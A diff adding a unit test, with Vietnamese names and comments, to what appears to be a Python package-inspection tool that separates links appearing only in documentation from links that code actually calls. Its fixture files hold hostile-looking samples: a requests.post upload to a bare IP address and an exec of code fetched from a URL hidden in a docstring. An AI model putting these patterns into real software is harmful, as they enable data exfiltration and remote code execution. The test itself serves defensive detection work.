@@ -267,3 +267,18 @@ def test_yanked_shown_only_when_true(tmp_path):
     led = Ledger(tmp_path, "x")
     assert "yanked" not in led.observe("hash_lookup", {"pypi": {"on_pypi": True, "yanked": False}}, {}, "")
     assert '"yanked": true' in led.observe("hash_lookup", {"pypi": {"on_pypi": True, "yanked": True}}, {}, "")
+
+
+def test_bo_dia_chi_chi_nam_trong_tai_lieu(tmp_path):
+    (tmp_path / "setup.py").write_text('from setuptools import setup\nsetup(name="x", url="https://trangchu-goi.dev/x")\n', encoding="utf-8")
+    (tmp_path / "a.py").write_text('"""Xem\nhttps://tailieu-goi.dev/dung\n"""\nimport requests  # https://ghichu-goi.dev/1\n'
+                                   'requests.post("http://45.61.137.90/up")\nurl = "https://nhan-du-lieu.dev/c"\n', encoding="utf-8")
+    (tmp_path / "b.py").write_text('"""\nhttps://an-trong-doc.dev/p\n"""\nexec(fetch(__doc__))\n', encoding="utf-8")
+    lg = Ledger(root=tmp_path)
+    assert lg.only_in_docs("setup.py", "https://trangchu-goi.dev/x")
+    assert lg.only_in_docs("a.py", "https://tailieu-goi.dev/dung")
+    assert lg.only_in_docs("a.py", "https://ghichu-goi.dev/1")
+    assert not lg.only_in_docs("a.py", "http://45.61.137.90/up")
+    assert not lg.only_in_docs("a.py", "https://nhan-du-lieu.dev/c")       # biến tên url không phải link trang chủ
+    assert not lg.only_in_docs("b.py", "https://an-trong-doc.dev/p")       # mã đọc __doc__ thì docstring là mã
+    assert not lg.only_in_docs("a.py", "http://gia-tri-da-giai.dev")       # lấy từ chuỗi mã hoá, không có trong file
